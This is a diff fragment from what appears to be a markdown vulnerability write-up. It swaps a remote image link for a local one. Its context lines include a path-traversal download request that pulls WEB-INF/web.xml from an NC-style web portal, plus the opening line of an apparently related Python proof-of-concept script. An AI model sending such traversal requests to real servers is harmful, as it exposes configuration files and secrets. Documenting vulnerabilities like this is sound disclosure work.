@@ -15,7 +15,7 @@ GET /portal/pt/downCourseWare/download?fileName=../webapps/nc_web/WEB-INF/web.xm
 Host: ip
 ```
 
-![image-20240607191758304](https://sydgz2-1310358933.cos.ap-guangzhou.myqcloud.com/pic/202406071917393.png)
+![image-20240607191758304](images/FHE0G202406071917393.png)
 
 ```python
 #!/usr/bin/env python
